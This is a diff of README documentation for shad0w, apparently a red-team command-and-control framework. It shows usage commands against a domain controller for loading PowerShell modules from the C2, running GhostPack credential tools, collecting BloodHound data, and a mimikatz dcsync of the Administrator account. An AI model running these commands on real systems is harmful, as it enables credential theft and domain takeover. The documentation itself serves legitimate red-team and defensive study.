@@ -398,29 +398,25 @@ There is also support for unmanaged PowerShell execution. It is handled via the 
 Using the -c flag will execute a single powershell query.
 
 shad0w(SYSTEM@DC01) ≫ psh -c Write-Output $PSversionTable
-shad0w_psh_c
 
 It's also possible to use modules. To list the currently available modules you can use the -l flag. Modules can be added by placing them in the scripts directory and rebuilding shad0w.
 
 shad0w(SYSTEM@DC01) ≫ psh -l
-shad0w_psh_l
 
 To import a module (or modules) you need to use the -m flag. This will host the modules on a random path on the C2, it will then be downloaded and invoked before the command given via -c is executed.
 
 shad0w(SYSTEM@DC01) ≫ psh -m GetHash -c Invoke-GetHash
 shad0w(SYSTEM@DC01) ≫ psh -m GetHash,PowerUp -c Invoke-AllChecks; Invoke-GetHash
-shad0w_psh_m
 
 You can get infomation about a modules using the -i flag.
 
-## .NET Enumeration
+### .NET Enumeration
 
 You can list the available .NET versions via the dotnet command.
 
 shad0w(SYSTEM@DC01) ≫ dotnet
-shad0w_dotnet
 
-## GhostPack
+### GhostPack
 
 I have written modules for all of the GhostPack binarys. This allows you to run them from a single command, without having to execute anything.
 
@@ -432,37 +428,31 @@ shad0w(SYSTEM@DC01) ≫ sharpup
 shad0w(SYSTEM@DC01) ≫ safetykatz
 shad0w(SYSTEM@DC01) ≫ sharpdump
 shad0w(SYSTEM@DC01) ≫ sharpchrome
-shad0w_rubeus
 
-Using these modules its possible to perform a range of lateral movement techniques with ease.
+Using these modules, it is possible to perform a range of lateral movement techniques with ease.
 
-## BloodHound
+### BloodHound
 
-There is bloodhound support via the sharphound command, like all modules it supports all the command line switches of the original program.
+There is BloodHound support via the `sharphound` command. Like all modules, it supports all the command line switches of the original program.
 
 shad0w(SYSTEM@DC01) ≫ sharphound
 Once sharphound has run you can use the download command to download the output.
 
 shad0w(SYSTEM@DC01) ≫ download 20200920035847_BloodHound.zip
-shad0w_bloodhound
 
-## Mimikatz
+### Mimikatz
 
-There is also a built in mimikatz module. This extends features even further allowing you to perform actions such as dcsync and pth much easier.
-
-As this is an example I will show dcsyncing from the DC, but it obviously still works in other locations and situations.
+This extends features even further allowing you to perform actions such as dcsync and pth much easier.
 
 shad0w(SYSTEM@DC01) ≫ mimikatz -x "lsadump::dcsync /user:Administrator"
-shad0w_mimikatz_dcsync
 
-## Killing A Beacon
+### Killing A Beacon
 
-Finally when its time to end the life of a beacon it can be done with the die command. This will warn you, then when you provide the -y command the beacon will be killed.
+Use `die` to kill a beacon. You will receive a warning. When you provide the -y command the beacon will be killed.
 
 shad0w(SYSTEM@DC01) ≫ die
 shad0w(SYSTEM@DC01) ≫ die -y
-shad0w_die
 
-## The Future
+# The Future
 
-I am working on implementing a team server and GUI clients along with some cool new features. If you want to help development feel free to make pull requests on the github or DM me on my twitter @_batsec_ if you want to know where I could need some help.
+I am working on implementing a team server and GUI clients along with some cool new features. If you want to help with the development, feel free to make pull requests or DM me on twitter @_batsec_.
